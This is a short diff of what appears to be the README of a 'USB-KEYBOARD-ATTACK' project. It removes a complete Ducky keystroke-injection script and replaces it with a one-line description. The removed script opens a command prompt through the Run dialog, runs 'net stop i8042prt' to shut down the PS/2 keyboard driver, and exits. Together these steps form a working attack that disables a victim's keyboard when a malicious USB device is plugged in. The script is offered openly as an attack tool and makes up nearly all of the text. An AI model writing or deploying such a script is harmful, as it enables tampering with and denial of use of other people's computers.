@@ -1,12 +1,3 @@
 # USB-KEYBOARD-ATTACK
 
-GUI r
-DELAY 500
-STRING cmd
-ENTER
-DELAY 1000
-STRING net stop i8042prt
-ENTER
-DELAY 500
-STRING exit
-ENTER
+Ducky script that will disable i8042prt.
